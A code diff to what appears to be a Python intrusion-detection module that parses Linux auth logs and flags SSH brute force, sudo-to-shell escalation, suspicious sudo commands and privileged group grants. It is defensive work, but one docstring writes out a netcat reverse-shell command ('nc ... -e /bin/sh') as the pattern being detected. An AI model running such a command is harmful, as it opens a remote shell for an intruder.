@@ -27,18 +27,39 @@ import database as db
 # Refined field extraction for common Linux daemons - real auth.log formats
 # ---------------------------------------------------------------------
 
+# The user name is whatever the client sent, spaces and " from 198.51.100.7
+# port 22" included. sshd writes the real address last, so the name is matched
+# greedily and the pattern is tied to the end of the line; matching the first
+# "from" let an attacker choose the address that gets blamed (and blocked).
+_SSHD_PEER = r"(?P<ip>[0-9A-Fa-f:.]+(?:%\w+)?)"
+_SSHD_END = r"(?: ssh2?)?(?:: .*)?\]?\s*$"
 SSHD_FAILED_RE = re.compile(
-    r"Failed password for (?:invalid user )?(?P<user>\S+) from (?P<ip>[\d.]+) port (?P<port>\d+)"
+    rf"Failed \S+ for (?:invalid user )?(?P<user>.*) from {_SSHD_PEER} port (?P<port>\d+){_SSHD_END}"
 )
 SSHD_ACCEPTED_RE = re.compile(
-    r"Accepted (?:password|publickey) for (?P<user>\S+) from (?P<ip>[\d.]+) port (?P<port>\d+)"
+    rf"Accepted \S+ for (?P<user>.*) from {_SSHD_PEER} port (?P<port>\d+){_SSHD_END}"
 )
-SSHD_INVALID_USER_RE = re.compile(r"Invalid user (?P<user>\S+) from (?P<ip>[\d.]+)")
+SSHD_INVALID_USER_RE = re.compile(rf"Invalid user (?P<user>.*) from {_SSHD_PEER}(?: port \d+)?\]?\s*$")
+# OpenSSH 9.8 and later log from the per-connection process "sshd-session".
+SSHD_TAGS = ("sshd", "sshd-session")
+# rsyslog folds identical lines into "message repeated 4 times: [ ... ]".
+SSHD_FAILURE_RE = re.compile(
+    r"(?:message repeated (?P<times>\d+) times: \[ ?)?"
+    r"(?:(?P<failed>Failed (?:password|keyboard-interactive\S*) for )|Invalid user )"
+)
 SUDO_RE = re.compile(r"^(?P<user>\S+)\s*:.*COMMAND=(?P<command>.+)$")
 SU_RE = re.compile(r"\(to (?P<target>\S+)\)\s*(?P<user>\S+) on")
 SU_SESSION_OPENED_RE = re.compile(r"session opened for user \S+ by (?P<user>[\w.\-]+)\(")
 USERADD_RE = re.compile(r"new user:\s*name=(?P<user>[^,\s]+)")
-USERMOD_GROUP_RE = re.compile(r"add '(?P<user>\S+)' to group '(?P<group>\S+)'")
+# usermod/useradd, gpasswd (which Debian's adduser calls), and SUSE wording.
+# The matching "shadow group" line is the same change logged a second time.
+GROUP_GRANT_RES = [
+    re.compile(r"add '(?P<user>[^']+)' to group '(?P<group>[^']+)'"),
+    re.compile(r"user (?P<user>\S+) added by \S+ to group (?P<group>\S+)"),
+    re.compile(r"members of group (?P<group>\S+) set by \S+ to (?P<user>\S+)"),
+    re.compile(r"account added to group - account=(?P<user>[^,]+), group=(?P<group>[^,]+)"),
+]
+PRIVILEGED_GROUPS = {"sudo", "wheel", "admin"}
 
 
 def refine_linux_fields(tag: str, message: str, fallback_user: str, fallback_ip: str):
@@ -49,10 +70,10 @@ def refine_linux_fields(tag: str, message: str, fallback_user: str, fallback_ip:
     right after the generic parse."""
     user, ip = fallback_user, fallback_ip
 
-    if tag == "sshd":
+    if tag in SSHD_TAGS:
         m = SSHD_FAILED_RE.search(message) or SSHD_ACCEPTED_RE.search(message) or SSHD_INVALID_USER_RE.search(message)
         if m:
-            user = m.group("user")
+            user = m.group("user").strip()
             ip = m.group("ip")
     elif tag == "sudo":
         m = SUDO_RE.search(message)
@@ -71,37 +92,72 @@ def refine_linux_fields(tag: str, message: str, fallback_user: str, fallback_ip:
 # the existing evaluate() pipeline once added to the RULES list there.
 # ---------------------------------------------------------------------
 
+def _ssh_failure(log: dict):
+    """(kind, number of attempts) for a failed sshd logon line, else None."""
+    if log["event_type"] not in [f"Syslog:{tag}" for tag in SSHD_TAGS]:
+        return None
+    m = SSHD_FAILURE_RE.match(log.get("message") or "")
+    if not m:
+        return None
+    return ("failed" if m.group("failed") else "invalid", int((m.group("times") or "1")[:6]))
+
+
 def rule_ssh_brute_force(new_log: dict):
     """5+ SSH failed password attempts, same user or IP, within 5 minutes.
     Linux equivalent of the Windows brute-force rule."""
-    if new_log["event_type"] != "Syslog:sshd":
-        return None
-    msg = (new_log.get("message") or "").lower()
-    if "failed password" not in msg and "invalid user" not in msg:
+    if not _ssh_failure(new_log):
         return None
 
-    recent = db.get_logs_since(minutes=5)
+    recent = [(l, _ssh_failure(l)) for l in db.get_logs_since(minutes=5)]
 
-    def is_failed_ssh(l):
-        m = (l.get("message") or "").lower()
-        return l["event_type"] == "Syslog:sshd" and ("failed password" in m or "invalid user" in m)
+    def attempts(field):
+        # An unknown user gives an "Invalid user" line AND a "Failed password"
+        # line for one attempt, so count the two kinds apart, not together.
+        totals = {}
+        for l, failure in recent:
+            if failure and new_log[field] and l[field] == new_log[field]:
+                kind, times = failure
+                totals[kind] = totals.get(kind, 0) + times
+        return max(totals.values(), default=0)
 
-    same_user = [l for l in recent if is_failed_ssh(l) and new_log["user"] and l["user"] == new_log["user"]]
-    same_ip = [l for l in recent if is_failed_ssh(l) and new_log["source_ip"] and l["source_ip"] == new_log["source_ip"]]
+    user_attempts, ip_attempts = attempts("user"), attempts("source_ip")
 
     base = {
         "related_user": new_log["user"], "related_ip": new_log["source_ip"],
         "mitre_id": "T1110", "mitre_technique": "Brute Force",
     }
-    if len(same_user) >= 5:
+    if user_attempts >= 5:
         return {**base, "rule_name": "SSH Brute Force - Repeated Failed Logons (User)", "severity": "High",
-                "description": f"{len(same_user)} failed SSH logon attempts for user "
+                "description": f"{user_attempts} failed SSH logon attempts for user "
                                 f"'{new_log['user']}' within 5 minutes."}
-    if len(same_ip) >= 5:
+    if ip_attempts >= 5:
         return {**base, "rule_name": "SSH Brute Force - Repeated Failed Logons (Source IP)", "severity": "High",
-                "description": f"{len(same_ip)} failed SSH logon attempts from IP "
+                "description": f"{ip_attempts} failed SSH logon attempts from IP "
                                 f"'{new_log['source_ip']}' within 5 minutes."}
     return None
+
+
+SHELLS = {"bash", "sh", "zsh", "dash", "ksh", "fish", "csh", "tcsh"}
+
+
+def _opens_root_shell(msg: str) -> bool:
+    """sudo to a shell or su, with or without options ("su -", "bash -i"), but
+    not to run one command or script, and not as another user."""
+    if "user=" in msg and "user=root" not in msg:
+        return False
+    # The working directory is logged before the command and may itself contain
+    # "COMMAND=", so look at every part rather than only the first.
+    for part in msg.split("command=")[1:]:
+        if re.search(r"(?:/bin/su|/bin/bash|/bin/sh)\s*$", part):
+            return True
+        words = part.split()
+        program = words[0].rsplit("/", 1)[-1] if words else ""
+        if "-c" in words:
+            continue
+        operands = [w for w in words[1:] if not w.startswith("-")]
+        if (program in SHELLS and not operands) or (program == "su" and operands in ([], ["root"])):
+            return True
+    return False
 
 
 def rule_linux_privilege_escalation(new_log: dict):
@@ -113,11 +169,13 @@ def rule_linux_privilege_escalation(new_log: dict):
         return {
             "rule_name": "Linux Privilege Escalation - su to root",
             "severity": "Medium",
-            "description": f"User '{new_log['user']}' switched to the root account via su.",
+            "description": (f"User '{new_log['user']}' tried to switch to the root account via su and failed."
+                            if "failed su" in msg else
+                            f"User '{new_log['user']}' switched to the root account via su."),
             "related_user": new_log["user"], "related_ip": new_log["source_ip"],
             "mitre_id": "T1548", "mitre_technique": "Abuse Elevation Control Mechanism",
         }
-    if new_log["event_type"] == "Syslog:sudo" and re.search(r"command=.*(/bin/su|/bin/bash|/bin/sh)\s*$", msg):
+    if new_log["event_type"] == "Syslog:sudo" and _opens_root_shell(msg):
         return {
             "rule_name": "Linux Privilege Escalation - sudo to shell",
             "severity": "Medium",
@@ -144,12 +202,23 @@ SUSPICIOUS_SUDO_PATTERNS = {
 }
 
 
+def _sudo_pattern(keyword: str):
+    """The words in order, as whole words, with other arguments allowed in
+    between: "nc -e" is "nc 203.0.113.9 4444 -e /bin/sh", not "rsync -e"."""
+    start = "" if keyword.startswith("/") else r"(?<![\w.-])"
+    return re.compile(start + r"(?:\s.*?)?\s+".join(re.escape(w) for w in keyword.split()) + r"(?!\w)")
+
+
+_SUDO_PATTERNS = {keyword: _sudo_pattern(keyword) for keyword in SUSPICIOUS_SUDO_PATTERNS}
+
+
 def rule_suspicious_sudo_command(new_log: dict):
     if new_log["event_type"] != "Syslog:sudo":
         return None
-    msg = (new_log.get("message") or "").lower()
+    # Only the command: the working directory may be called /opt/curl.
+    command = (new_log.get("message") or "").lower().partition("command=")[2]
     for keyword, (mitre_id, mitre_name) in SUSPICIOUS_SUDO_PATTERNS.items():
-        if keyword in msg:
+        if _SUDO_PATTERNS[keyword].search(command):
             return {
                 "rule_name": "Suspicious Sudo Command",
                 "severity": "High",
@@ -164,7 +233,11 @@ def rule_suspicious_sudo_command(new_log: dict):
 def rule_linux_user_created(new_log: dict):
     if new_log["event_type"] not in ("Syslog:useradd", "Syslog:adduser"):
         return None
-    m = USERADD_RE.search(new_log.get("message") or "")
+    message = new_log.get("message") or ""
+    # useradd also logs the private group, each group membership, and failures.
+    if message.startswith(("new group", "add '", "failed")):
+        return None
+    m = USERADD_RE.search(message)
     created_user = m.group("user") if m else new_log["user"]
     return {
         "rule_name": "New Linux User Created",
@@ -176,13 +249,14 @@ def rule_linux_user_created(new_log: dict):
 
 
 def rule_linux_user_added_to_privileged_group(new_log: dict):
-    if new_log["event_type"] not in ("Syslog:usermod", "Syslog:groupadd"):
+    if new_log["event_type"] not in ("Syslog:usermod", "Syslog:useradd", "Syslog:adduser",
+                                     "Syslog:gpasswd", "Syslog:groupadd"):
         return None
-    msg = (new_log.get("message") or "").lower()
-    if "sudo" not in msg and "wheel" not in msg and "admin" not in msg:
+    message = new_log.get("message") or ""
+    m = next((m for m in (r.search(message) for r in GROUP_GRANT_RES) if m), None)
+    if not m or m.group("group").strip().lower() not in PRIVILEGED_GROUPS:
         return None
-    m = USERMOD_GROUP_RE.search(new_log.get("message") or "")
-    user = m.group("user") if m else new_log["user"]
+    user = m.group("user")
     return {
         "rule_name": "Linux User Added to Privileged Group",
         "severity": "Critical",
